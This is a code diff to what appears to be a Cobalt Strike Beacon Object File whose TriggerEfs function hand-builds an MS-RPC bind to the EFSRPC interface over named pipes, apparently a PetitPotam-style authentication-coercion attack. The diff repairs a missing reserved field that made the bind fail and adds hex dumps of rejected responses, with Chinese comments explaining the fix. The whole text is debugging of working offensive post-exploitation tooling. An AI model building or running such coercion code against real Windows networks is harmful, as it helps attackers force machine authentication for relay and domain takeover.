@@ -170,6 +170,9 @@ static BOOL TriggerEfs(void)
         Put16(bind + i, 4280); i += 2;                 /* max_recv_frag */
         Put32(bind + i, 0);    i += 4;                 /* assoc_group */
         bind[i++] = 1; bind[i++] = 0;                  /* num_ctx_items, reserved */
+        Put16(bind + i, 0);    i += 2;                 /* reserved2 —— MS-RPCE p_cont_list_t 的这个 2 字节
+                                                          之前漏了：整个 body 少 2 字节 → p_cont_id 被
+                                                          当成 reserved2 读，服务端回 BIND_NACK (ptype=13) */
         Put16(bind + i, 0);    i += 2;                 /* p_cont_id */
         bind[i++] = 1; bind[i++] = 0;                  /* num_transfer_syntaxes, reserved */
         for (int k = 0; k < 16; k++) bind[i++] = kEfsrpc[k];
@@ -190,7 +193,14 @@ static BOOL TriggerEfs(void)
         }
         /* ptype 12 = BIND_ACK, 13 = BIND_NACK, 15 = FAULT */
         if (resp[2] != 12) {
-            BeaconPrintf(CALLBACK_OUTPUT, "efs: %s bind rejected (ptype=%u)\n", kPipes[pi], (unsigned)resp[2]);
+            /* 把前 24 字节打出来（NACK 的 provider_reason 在 body 起始处），
+               便于区分"包体格式不对"与"服务端不接受该接口/版本" */
+            BeaconPrintf(CALLBACK_OUTPUT, "efs: %s bind rejected (ptype=%u len=%lu) hex:",
+                         kPipes[pi], (unsigned)resp[2], read);
+            ULONG dumpLen = read < 24 ? read : 24;
+            for (ULONG k = 0; k < dumpLen; k++)
+                BeaconPrintf(CALLBACK_OUTPUT, " %02x", (unsigned)resp[k]);
+            BeaconPrintf(CALLBACK_OUTPUT, "\n");
             KERNEL32$CloseHandle(h);
             continue;
         }
